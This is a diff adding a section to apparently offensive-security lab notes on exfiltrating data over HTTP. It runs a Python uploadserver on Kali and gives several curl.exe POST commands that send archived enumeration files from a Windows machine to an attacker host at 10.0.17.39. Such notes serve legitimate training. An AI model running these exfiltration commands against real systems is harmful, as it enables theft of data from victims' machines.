@@ -385,4 +385,19 @@ Attackers use POST requests, these are built in to send data from one place to a
 
 - These are ways that we can exfiltrate across HTTP, I choose to work with upload server this is python based and uses windows PowerShell 
 
-First on Kali we need to download and run our upload server 
+First on Kali we need to download and run our upload server:
+```
+sudo apt update && sudo apt install pipx -y
+pipx install uploadserver
+cd ~/Desktop
+uploadserver 8080
+```
+On Windows POST the fiels using Powershell: 
+```
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_out.tar.gz"
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_out_7z.zip"
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_output_pscompress.zip"
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_output.cab"
+```
+
+Then on our Kali box verify that all the files land in the proper directory where you launched uploadserver from (Desktop)
